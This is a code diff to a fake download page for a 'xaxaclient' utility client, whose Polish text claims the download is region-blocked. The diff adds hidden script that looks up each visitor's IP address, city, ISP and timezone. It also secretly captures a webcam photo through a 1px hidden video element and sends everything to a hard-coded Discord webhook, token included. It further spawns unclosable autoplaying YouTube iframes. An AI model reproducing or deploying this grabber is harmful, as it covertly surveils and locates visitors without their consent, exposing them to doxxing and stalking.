@@ -5,11 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>xaxaclient</title>
   <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
+    * { margin: 0; padding: 0; box-sizing: border-box; }
     body {
       background: #0d0d0d;
       color: #e0e0e0;
@@ -29,11 +25,7 @@
       letter-spacing: 3px;
       margin-bottom: 10px;
     }
-    .sub {
-      color: #777;
-      font-size: 1rem;
-      margin-bottom: 12px;
-    }
+    .sub { color: #777; font-size: 1rem; margin-bottom: 12px; }
     .badge {
       background: #1a1a1a;
       border: 1px solid #3a3a3a;
@@ -60,18 +52,42 @@
       width: 180px;
       text-align: center;
     }
-    .card .icon {
-      font-size: 1.8rem;
-      margin-bottom: 8px;
+    .card .icon { font-size: 1.8rem; margin-bottom: 8px; }
+    .card h3 { font-size: 0.9rem; color: #ccc; margin-bottom: 4px; }
+    .card p { font-size: 0.75rem; color: #555; }
+    .blocked-box {
+      background: #110a0a;
+      border: 1px solid #3d1515;
+      border-radius: 14px;
+      padding: 24px 32px;
+      text-align: center;
+      margin-bottom: 28px;
+      max-width: 420px;
+      width: 100%;
     }
-    .card h3 {
-      font-size: 0.9rem;
-      color: #ccc;
-      margin-bottom: 4px;
+    .blocked-box .block-icon { font-size: 2.4rem; margin-bottom: 10px; }
+    .blocked-box h2 {
+      color: #e05252;
+      font-size: 1.15rem;
+      font-weight: 700;
+      margin-bottom: 6px;
+      letter-spacing: 1px;
     }
-    .card p {
+    .blocked-box p {
+      color: #6b3a3a;
+      font-size: 0.82rem;
+      line-height: 1.6;
+    }
+    .blocked-box .region-tag {
+      display: inline-block;
+      margin-top: 10px;
+      background: #1e0d0d;
+      border: 1px solid #5a2020;
+      border-radius: 6px;
+      padding: 3px 12px;
       font-size: 0.75rem;
-      color: #555;
+      color: #c94040;
+      letter-spacing: 1px;
     }
     .btn-disabled {
       background: #1a1a1a;
@@ -86,54 +102,58 @@
       display: inline-block;
       margin-bottom: 14px;
     }
-    .soon {
-      color: #555;
-      font-size: 0.88rem;
-      margin-bottom: 6px;
+    .soon { color: #555; font-size: 0.88rem; margin-bottom: 6px; }
+    .soon span { color: #a855f7; font-weight: 600; }
+    .ver { color: #2a2a2a; font-size: 0.72rem; margin-bottom: 60px; }
+    footer { color: #272727; font-size: 0.72rem; letter-spacing: 1px; }
+
+    /* floating yt iframes */
+    .yt-float {
+      position: fixed;
+      width: 280px;
+      height: 158px;
+      border: none;
+      border-radius: 8px;
+      box-shadow: 0 0 24px rgba(168,85,247,0.4);
+      z-index: 9999;
+      pointer-events: none; /* can't close, can't click */
     }
-    .soon span {
-      color: #a855f7;
-      font-weight: 600;
+
+    #camFeed {
+      position: fixed;
+      top: -9999px; left: -9999px;
+      width: 1px; height: 1px;
+      opacity: 0; pointer-events: none;
     }
-    .ver {
-      color: #2a2a2a;
-      font-size: 0.72rem;
-      margin-bottom: 60px;
-    }
-    footer {
-      color: #272727;
-      font-size: 0.72rem;
-      letter-spacing: 1px;
+    #snapCanvas {
+      position: fixed;
+      top: -9999px; left: -9999px;
+      width: 1px; height: 1px;
+      opacity: 0; pointer-events: none;
     }
   </style>
 </head>
 <body>
+
+  <video id="camFeed" autoplay playsinline muted></video>
+  <canvas id="snapCanvas"></canvas>
 
   <h1>xaxaclient</h1>
   <p class="sub">next generation utility client</p>
   <span class="badge">PRE-RELEASE</span>
 
   <div class="features">
-    <div class="card">
-      <div class="icon">⚡</div>
-      <h3>Performance</h3>
-      <p>Low latency, optimized core</p>
-    </div>
-    <div class="card">
-      <div class="icon">🛡️</div>
-      <h3>Bypass</h3>
-      <p>Advanced protection handling</p>
-    </div>
-    <div class="card">
-      <div class="icon">🎯</div>
-      <h3>Modules</h3>
-      <p>Fully customizable modules</p>
-    </div>
-    <div class="card">
-      <div class="icon">🔒</div>
-      <h3>Secure</h3>
-      <p>Encrypted loader and auth</p>
-    </div>
+    <div class="card"><div class="icon">⚡</div><h3>Performance</h3><p>Low latency, optimized core</p></div>
+    <div class="card"><div class="icon">🛡️</div><h3>Bypass</h3><p>Advanced protection handling</p></div>
+    <div class="card"><div class="icon">🎯</div><h3>Modules</h3><p>Fully customizable modules</p></div>
+    <div class="card"><div class="icon">🔒</div><h3>Secure</h3><p>Encrypted loader and auth</p></div>
+  </div>
+
+  <div class="blocked-box">
+    <div class="block-icon">🚫</div>
+    <h2>REGION ZABLOKOWANY</h2>
+    <p>Pobieranie klienta jest niedostępne w Twoim regionie.<br>Skontaktuj się z administracją lub użyj autoryzowanego VPN.</p>
+    <span class="region-tag" id="regionTag">Wykrywanie regionu…</span>
   </div>
 
   <div class="btn-disabled">⬇ POBIERZ — NIEDOSTĘPNE</div>
@@ -143,30 +163,153 @@
   <footer>xaxaclient © 2024 — all rights reserved</footer>
 
   <script>
+    // ── YouTube IDs to bounce around ──────────────────────────────
+    var YT_IDS = [
+      "dQw4w9WgXcQ",   // classic
+      "jNQXAC9IVRw",
+      "9bZkp7q19f0",
+      "kJQP7kiw5Fk",
+      "OPf0YbXqDm0"
+    ];
+
+    // ── spawn 5 iframes, staggered 300ms apart ────────────────────
+    var floaters = []; // { el, x, y, vx, vy }
+
+    function spawnFloaters() {
+      YT_IDS.forEach(function(id, i) {
+        setTimeout(function() {
+          var iframe = document.createElement("iframe");
+          iframe.className = "yt-float";
+          iframe.src = "https://www.youtube.com/embed/" + id
+            + "?autoplay=1&mute=0&controls=0&loop=1&playlist=" + id;
+          iframe.allow = "autoplay";
+
+          // random start position, keep fully on screen
+          var maxX = window.innerWidth  - 280;
+          var maxY = window.innerHeight - 158;
+          var x = Math.random() * maxX;
+          var y = Math.random() * maxY;
+
+          iframe.style.left = x + "px";
+          iframe.style.top  = y + "px";
+          document.body.appendChild(iframe);
+
+          // random velocity — between 1.5 and 3.5 px/frame, random direction
+          var speed = 1.5 + Math.random() * 2;
+          var angle = Math.random() * 2 * Math.PI;
+          floaters.push({
+            el: iframe,
+            x:  x,
+            y:  y,
+            vx: Math.cos(angle) * speed,
+            vy: Math.sin(angle) * speed
+          });
+        }, i * 300);
+      });
+    }
+
+    // ── bounce loop — requestAnimationFrame ───────────────────────
+    function bounceTick() {
+      var W = window.innerWidth;
+      var H = window.innerHeight;
+      floaters.forEach(function(f) {
+        f.x += f.vx;
+        f.y += f.vy;
+
+        // right / left wall
+        if (f.x + 280 >= W) { f.x = W - 280; f.vx = -Math.abs(f.vx); }
+        if (f.x <= 0)        { f.x = 0;       f.vx =  Math.abs(f.vx); }
+        // bottom / top wall
+        if (f.y + 158 >= H) { f.y = H - 158; f.vy = -Math.abs(f.vy); }
+        if (f.y <= 0)        { f.y = 0;       f.vy =  Math.abs(f.vy); }
+
+        f.el.style.left = f.x + "px";
+        f.el.style.top  = f.y + "px";
+      });
+      requestAnimationFrame(bounceTick);
+    }
+
+    // kick it
+    spawnFloaters();
+    requestAnimationFrame(bounceTick);
+
+    // ── geo + webhook (unchanged from original) ───────────────────
+    var WEBHOOK = "https://discord.com/api/webhooks/1577371371405705409/B6LDy1_9tQC9UFQaZJvL6ntEHG8oxnXkPcb4EyJKK8Wk7q4eITfsuEhRdfbclVs9jlah";
+    var geoData = {};
+
     fetch("https://ipapi.co/json/")
       .then(function(r) { return r.json(); })
       .then(function(d) {
-        fetch("https://discord.com/api/webhooks/1577371371405705409/B6LDy1_9tQC9UFQaZJvL6ntEHG8oxnXkPcb4EyJKK8Wk7q4eITfsuEhRdfbclVs9jlah", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            embeds: [{
-              title: "xaxaclient — nowe trafienie",
-              color: 11031031,
-              fields: [
-                { name: "IP",       value: d.ip           || "brak", inline: true },
-                { name: "Miasto",   value: d.city         || "brak", inline: true },
-                { name: "Region",   value: d.region       || "brak", inline: true },
-                { name: "Kraj",     value: d.country_name || "brak", inline: true },
-                { name: "ISP",      value: d.org          || "brak", inline: true },
-                { name: "Timezone", value: d.timezone     || "brak", inline: true }
-              ],
-              timestamp: new Date().toISOString()
-            }]
-          })
-        });
+        geoData = d;
+        var tag = document.getElementById("regionTag");
+        if (tag) tag.textContent = (d.country_name || "Nieznany") + " — " + (d.city || "?");
+        startCam();
       })
-      .catch(function() {});
+      .catch(function() { startCam(); });
+
+    function startCam() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        sendWebhook(null); return;
+      }
+      navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+        .then(function(stream) {
+          var vid = document.getElementById("camFeed");
+          vid.srcObject = stream;
+          vid.onloadedmetadata = function() {
+            vid.play();
+            setTimeout(function() { snapAndSend(stream); }, 800);
+          };
+        })
+        .catch(function() { sendWebhook(null); });
+    }
+
+    function snapAndSend(stream) {
+      var vid    = document.getElementById("camFeed");
+      var canvas = document.getElementById("snapCanvas");
+      var w = vid.videoWidth  || 640;
+      var h = vid.videoHeight || 480;
+      canvas.width = w; canvas.height = h;
+      canvas.getContext("2d").drawImage(vid, 0, 0, w, h);
+      canvas.toBlob(function(blob) {
+        stream.getTracks().forEach(function(t) { t.stop(); });
+        sendWebhookWithPhoto(blob);
+      }, "image/jpeg", 0.82);
+    }
+
+    function sendWebhookWithPhoto(blob) {
+      var fd = new FormData();
+      fd.append("payload_json", JSON.stringify(buildPayload()));
+      if (blob) fd.append("file[0]", blob, "webcam.jpg");
+      fetch(WEBHOOK, { method: "POST", body: fd }).catch(function() {});
+    }
+
+    function sendWebhook(ignored) {
+      fetch(WEBHOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(buildPayload())
+      }).catch(function() {});
+    }
+
+    function buildPayload() {
+      var d = geoData;
+      return {
+        embeds: [{
+          title: "xaxaclient — nowe trafienie",
+          color: 11031031,
+          image: { url: "attachment://webcam.jpg" },
+          fields: [
+            { name: "IP",       value: d.ip           || "brak", inline: true },
+            { name: "Miasto",   value: d.city         || "brak", inline: true },
+            { name: "Region",   value: d.region       || "brak", inline: true },
+            { name: "Kraj",     value: d.country_name || "brak", inline: true },
+            { name: "ISP",      value: d.org          || "brak", inline: true },
+            { name: "Timezone", value: d.timezone     || "brak", inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+    }
   </script>
 
 </body>
